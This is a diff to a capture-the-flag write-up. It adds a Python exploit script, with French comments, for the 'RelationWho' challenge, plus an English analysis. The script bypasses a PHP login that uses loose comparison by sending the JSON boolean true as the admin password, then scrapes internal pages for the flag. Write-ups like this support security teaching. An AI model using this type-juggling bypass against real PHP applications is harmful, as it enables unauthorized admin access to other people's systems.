@@ -68,6 +68,46 @@ This is an authentication bypass through type juggling (CWE-697: incorrect compa
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "RelationWho" (Hack The Holiday's 2026, EASY, 100 pts)
+------------------------------------------------------------------------------
+CRM "Relately". Le login (POST /api/login.php) accepte du JSON {username,password}
+et compare le mot de passe de maniere LACHE (==) en PHP. En envoyant
+password = true (booleen JSON), la comparaison lache true == <hash> vaut true
+=> bypass d'authentification (type juggling). On se connecte en admin et le
+flag est sur /settings.php.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+S = requests.Session()
+
+def main():
+    # Type juggling : password booleen true -> comparaison lache cote PHP
+    r = S.post(BASE + "/api/login.php",
+               json={"username": "admin", "password": True}, timeout=20)
+    print("[*] login admin / password=true ->", r.text.strip())
+
+    # session etablie (cookie PHPSESSID) -> on lit les pages internes
+    for p in ["/settings.php", "/dashboard.php", "/contacts.php"]:
+        t = S.get(BASE + p, timeout=20).text
+        m = re.search(r"WEBVERSE\{[^}]+\}", t)
+        print(f"[*] {p:<16} -> {'FLAG!' if m else 'ok'}")
+        if m:
+            print("\n[+] FLAG :", m.group(0)); return
+    print("[-] flag non trouve")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** The login is a PHP API that receives a JSON `{username, password}`. It resists SQL and NoSQL injection, but because the input is typed (JSON), we can send `password` as a boolean. The PHP code compares the password with the loose `==` operator; `true == "<non-empty string>"` is true in PHP. Sending `{"username":"admin","password":true}` authenticates us as admin with no password. The resulting session grants access to the internal pages, and the flag is on `/settings.php`.
